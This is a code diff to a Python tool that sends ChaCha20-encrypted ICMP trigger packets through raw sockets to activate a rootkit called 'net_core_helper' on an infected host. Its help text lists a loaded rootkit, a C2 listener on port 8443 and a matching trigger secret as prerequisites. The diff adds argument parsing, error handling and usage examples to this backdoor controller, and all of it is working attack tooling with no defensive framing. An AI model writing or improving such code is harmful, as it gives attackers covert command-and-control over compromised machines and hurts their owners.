@@ -84,19 +84,122 @@ def create_icmp_packet(packet_id, sequence):
 
 
 def send_magic_trigger(target_ip, count=3, interval=1.0):
+    try:
+        sock = socket.socket(socket.AF_INET, socket.SOCK_RAW, socket.IPPROTO_ICMP)
+        sock.settimeout(2)
+    except PermissionError:
+        print("[!] ERROR: Permission denied")
+        print(f"[!] Run with: sudo {sys.argv[0]} {target_ip}")
+        return False
+
+    print(f"[*] Target: {target_ip}")
+    print(f"[*] Magic sequence: {MAGIC_SEQ} (chacha20 payload, no plaintext signature)")
+    print(f"[*] Sending {count} packets with interval of {interval}s")
+    print()
+
+    success_count = 0
     for i in range(count):
-        pid = int(time.time()) & 0xffff
-        packet = create_icmp_packet(pid, MAGIC_SEQ)
-        s = socket.socket(socket.AF_INET, socket.SOCK_RAW, socket.IPPROTO_ICMP)
-        s.sendto(packet, (target_ip, 0))
-        s.close()
-        print(f"[+] trigger {i+1}/{count} sent (seq={MAGIC_SEQ}, encrypted payload)")
-        if i < count - 1:
-            time.sleep(interval)
+        try:
+            pid = int(time.time()) & 0xffff
+            packet = create_icmp_packet(pid, MAGIC_SEQ)
+            sock.sendto(packet, (target_ip, 0))
+            print(f"[+] Packet {i+1}/{count} sent [{len(packet)} bytes]")
+            success_count += 1
+            if i < count - 1:
+                time.sleep(interval)
+        except socket.gaierror:
+            print(f"[!] ERROR: Invalid address: {target_ip}")
+            sock.close()
+            return False
+        except socket.error as e:
+            print(f"[!] Error sending packet {i+1}: {e}")
+        except Exception as e:
+            print(f"[!] Error sending packet {i+1}: {e}")
+
+    sock.close()
+    print()
+    print(f"[GG] {success_count}/{count} packets sent successfully")
+    print("[*] Connection should be established within 5-15 seconds")
+    print()
+    return success_count > 0
+
+
+def show_usage():
+    print(f"""
+Use: sudo {sys.argv[0]} <TARGET_IP> [OPTIONS]
+
+Arguments:
+    TARGET_IP       IP of the machine infected with net_core_helper
+
+Options:
+    -c, --count N   Number of packets to send (default: 3)
+    -i, --interval  Inter-packet interval in seconds (default: 1.0)
+    -h, --help      Show this msg
+
+Payload is chacha20-encrypted (seq + nonce + ciphertext); a plaintext
+signature never appears on the wire.
+
+Examples:
+    sudo {sys.argv[0]} 192.168.1.100
+    sudo {sys.argv[0]} 10.0.0.50 -c 5 -i 0.5
+
+Prerequisites:
+    1. rootkit loaded on the target machine
+    2. listener running on the C2 port (default 8443)
+    3. TRIGGER_SECRET / ICMP_MAGIC_SEQ matching the module build
+    """)
+
+
+def main():
+    if len(sys.argv) < 2 or '-h' in sys.argv or '--help' in sys.argv:
+        show_usage()
+        sys.exit(0 if '-h' in sys.argv or '--help' in sys.argv else 1)
+
+    target_ip = sys.argv[1]
+    count = 3
+    interval = 1.0
+
+    i = 2
+    while i < len(sys.argv):
+        if sys.argv[i] in ['-c', '--count']:
+            if i + 1 < len(sys.argv):
+                try:
+                    count = int(sys.argv[i + 1])
+                    i += 2
+                    continue
+                except ValueError:
+                    print(f"[!] Invalid value for count: {sys.argv[i + 1]}")
+                    sys.exit(1)
+
+        if sys.argv[i] in ['-i', '--interval']:
+            if i + 1 < len(sys.argv):
+                try:
+                    interval = float(sys.argv[i + 1])
+                    i += 2
+                    continue
+                except ValueError:
+                    print(f"[!] Invalid value for interval: {sys.argv[i + 1]}")
+                    sys.exit(1)
+
+        print(f"[!] Unknown option: {sys.argv[i]}")
+        sys.exit(1)
+
+    if count < 1 or count > 10:
+        print("[!] Count must be between 1 and 10")
+        sys.exit(1)
+
+    if interval < 0.1 or interval > 10.0:
+        print("[!] Interval must be between 0.1 and 10.0 seconds")
+        sys.exit(1)
+
+    success = send_magic_trigger(target_ip, count, interval)
+    sys.exit(0 if success else 1)
 
 
 if __name__ == "__main__":
-    if len(sys.argv) < 2:
-        print(f"Usage: {sys.argv[0]} <target_ip>")
-        sys.exit(1)
-    send_magic_trigger(sys.argv[1])
+    try:
+        main()
+    except KeyboardInterrupt:
+        print()
+        print("[!] Stopped")
+        sys.exit(130)
